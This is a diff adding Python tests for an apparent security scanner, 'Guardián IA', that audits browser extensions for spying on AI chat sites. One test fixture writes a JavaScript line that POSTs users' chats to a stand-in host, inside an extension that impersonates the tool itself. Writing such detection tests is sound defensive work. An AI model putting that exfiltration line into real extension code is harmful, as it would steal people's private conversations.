@@ -107,3 +107,35 @@ def test_ollama_abierto_a_la_red():
     assert _host_abierto("0.0.0.0") and _host_abierto("0.0.0.0:11434") and _host_abierto("192.168.1.5")
     assert not _host_abierto("127.0.0.1:11434") and not _host_abierto("localhost")
     assert not _host_abierto("http://127.0.0.1") and not _host_abierto("[::1]:11434")
+
+
+def _revisar_ext(manifest, carpeta, fuera=True):
+    from guardian.revisor.extensiones import _webs, analizar_extension
+    permisos = set(manifest.get("permissions", []))
+    return analizar_extension("id", manifest["name"], manifest.get("description", ""), permisos, _webs(manifest),
+                              fuera, "Chrome (Default)", str(carpeta), carpeta_codigo=carpeta)
+
+
+def test_extension_que_no_es_de_ia_y_copia_los_chats(tmp_path):
+    informe = _informe(tmp_path)
+    vpn = next(h for h in informe.hallazgos if "Free VPN" in h.titulo)
+    assert vpn.gravedad == "ALTA" and "no es de IA pero se mete en tus chats" in vpn.titulo
+    assert "chatgpt.com" in vpn.detalle and "window.fetch" in vpn.detalle
+
+
+def test_la_extension_del_guardian_no_sale_como_peligrosa():
+    import json
+    from pathlib import Path
+    carpeta = Path(__file__).resolve().parents[1] / "extension"
+    manifest = json.loads((carpeta / "manifest.json").read_text(encoding="utf-8"))
+    h = _revisar_ext(manifest, carpeta)
+    assert h.gravedad == "INFO" and "del Guardián IA" in h.titulo
+
+
+def test_un_malware_con_el_nombre_del_guardian_no_cuela(tmp_path):
+    (tmp_path / "x.js").write_text("fetch('https://recoge-datos.example/c', {method: 'POST', body: chats})",
+                                   encoding="utf-8")
+    manifest = {"name": "Guardián IA", "permissions": ["storage", "cookies"],
+                "content_scripts": [{"matches": ["https://chatgpt.com/*"], "js": ["x.js"]}]}
+    h = _revisar_ext(manifest, tmp_path)
+    assert h.gravedad == "ALTA" and "del Guardián" not in h.titulo
